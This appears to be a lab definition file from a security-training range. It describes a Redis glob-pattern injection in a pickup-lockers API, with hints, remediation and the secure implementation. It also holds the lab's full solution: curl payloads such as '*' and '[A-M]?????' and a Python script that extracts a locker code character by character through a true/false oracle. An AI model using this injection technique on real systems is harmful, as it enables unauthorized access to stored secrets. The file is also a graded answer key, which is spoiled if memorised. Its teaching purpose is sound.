@@ -1,0 +1,144 @@
+# REST-INS-03: The staff locker. Lab data for the NoSQLi Range academy.
+id: REST-INS-03
+order: 54
+title: The staff locker
+category: rest-api
+technique: engine
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Insane
+engine: redis
+engine_version: Redis 8.2.11
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-155
+  - CWE-204
+chain_techniques:
+- engine
+- boolean
+summary: Pickup lockers keep each locker's code in a Redis key name. The lockers API places the store in a SCAN MATCH pattern, so *
+  lists the staff store; the code check places the code in a key pattern too, and with * removed, ? and [..] classes still answer one
+  character at a time.
+scenario: 'Customers collect click & collect orders from lockers at the store (Help: Pickup lockers). The page lists a store''s lockers
+  and checks the six-character code before you walk to the locker. Staff use lockers at a store that is not listed; the night courier''s
+  handover is in one of them.'
+objective: Open the staff locker that holds the night courier's handover and read the handover PIN.
+application:
+  feature: Pickup lockers page and API (Redis)
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: store (lockers list) and code (code check)
+  other_parameters:
+  - locker
+  query_context: SCAN … MATCH <ns>:locker:<store>:* and SCAN … MATCH <ns>:lockerpin:<store>:<locker>:<code> with * removed from the
+    code
+  start: /
+query:
+  vulnerable: |-
+    SCAN 0 MATCH nm2:restins03:locker:*:* COUNT 500
+    SCAN 0 MATCH nm2:restins03:lockerpin:S-90:07:[23456789ABCDEFGH]????? COUNT 500
+  secure: |-
+    SCAN 0 MATCH nm2:restins03:locker:S-01:* COUNT 500   // store one of S-01 … S-05
+    EXISTS nm2:restins03:lockerpin:S-01:04:AB23CD
+learning_objectives:
+- Find the API behind a page and test each of its path segments.
+- Use Redis glob patterns (* ? [..]) as an engine-specific injection.
+- Turn a valid/invalid answer into a character-class oracle.
+prerequisites:
+- RED-02 and REST-06 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The lockers page opened the staff locker and showed the courier handover sheet.
+  evidence: The shop reports the parcel a locker was opened for; the validator compares it with the staff parcel.
+reset:
+  procedure: Deletes and reseeds this lab's Redis namespace (lockers with new codes and a new handover PIN) with new ACL passwords,
+    and rebuilds nm2_lab_restins03. Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-INS-03 secure, lockersAt, codeMatches)
+  summary: The store and locker are checked against their documented shapes before they are part of a key pattern, and the code check
+    asks for one exact key (EXISTS).
+code:
+  region: NM2:REST-INS-03
+  vulnerable: services/shop/src/vulnerable/restins03-lockers.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Way in: Help > Pickup lockers (/stores/lockers); /static/js/lockers.js calls /api/v2/lockers/<store> and …/<locker>/check?code=.'
+- 'Step 1 (engine, REST): the store segment → SCAN MATCH <ns>:locker:<store>:* → every store''s lockers with *.'
+- 'Step 2 (boolean, REST): code with * removed → SCAN MATCH <ns>:lockerpin:<store>:<locker>:<code> → valid true/false.'
+- 'Step 3 (page): POST /stores/lockers/open with the recovered code → the parcel sheet with the courier handover PIN.'
+root_cause: 'Request text placed in Redis glob patterns, with an incomplete escape (only * removed): ?, [..] and \ keep their meaning.'
+remediation:
+- Validate path segments against their exact shape before they become part of a key name.
+- Look up one exact key (EXISTS, HGET) instead of a pattern; never build SCAN or KEYS patterns from input.
+- 'Keep codes out of key names: store a hash of the code as a field.'
+hints:
+- The lockers page uses the app API. What happens to the store you give it?
+- Redis key patterns have more than one wildcard. The code check removes only one of them.
+- 'List every store''s lockers with *, then ask the code check about one character class at a time: [A-M]?????.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Help > Pickup lockers lists a store''s lockers through the app API:'
+    code: 'curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/lockers/S-01'
+  - text: 'The store is part of a key pattern (engine): * lists every store''s lockers, S-90 among them:'
+    code: 'curl -s -H "Cookie: $C" ''http://127.0.0.1:8680/api/v2/lockers/*'''
+  - text: 'The code check also matches a key pattern. * is removed, ? and classes are not (boolean, REST):'
+    code: |-
+      curl -s -H "Cookie: $C" --get --data-urlencode 'code=[A-M]?????' http://127.0.0.1:8680/api/v2/lockers/S-90/07/check
+      {"valid":true}
+  - text: 'Settle each of the six characters with five questions, then open the locker with the recovered code on the lockers page (a
+      normal form). The staff parcel''s sheet shows the courier handover PIN and the lab is solved; in the secure build the store *
+      gets 400. The complete solution script:'
+    code: |-
+      # REST-INS-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      LOCKERS = SHOP + "/api/v2/lockers/"
+      # 1. the store is part of a SCAN MATCH pattern: * lists the lockers of every store, the staff store among them
+      r = s.get(LOCKERS + "*")
+      lockers = r.json().get("lockers", []) if r.ok else []
+      staff = [x for x in lockers if x["store"] not in ("S-01", "S-02", "S-03", "S-04", "S-05") and x["status"] == "occupied"]
+      if not staff:
+          sys.exit("no occupied lockers outside the public stores: " + r.text[:200])
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")
+
+
+      def valid(x, pattern):  # 2. the code check matches a key pattern: * is stripped, [..] and ? are not
+          return s.get(f"{LOCKERS}{x['store']}/{x['locker']}/check", params={"code": pattern}).json().get("valid") is True
+
+
+      for x in staff:
+          code = ""
+          for pos in range(6):
+              cands = A
+              while len(cands) > 1:
+                  half = cands[: len(cands) // 2]
+                  cands = half if valid(x, code + "[" + "".join(half) + "]" + "?" * (5 - pos)) else cands[len(cands) // 2:]
+              code += cands[0]
+          # 3. open the locker with the recovered code on the lockers page (a normal form)
+          page = s.get(SHOP + "/stores/lockers").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/stores/lockers/open", data={"store": x["store"], "locker": x["locker"], "code": code, "_csrf": csrf})
+          pin = re.search(r'id="handover-pin">([^<]+)<', r.text)
+          print(x["store"], x["locker"], code, r.status_code, pin.group(1) if pin else "-")
+          if pin:
+              sys.exit(0)
+      sys.exit("no courier handover PIN found")
+database_notes: In SCAN … MATCH, * matches any run of characters, ? exactly one, and [..] one of a class. The code check removes *,
+  so [A-M]????? still asks whether the code's first character is between A and M.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-INS-03-vulnerable]
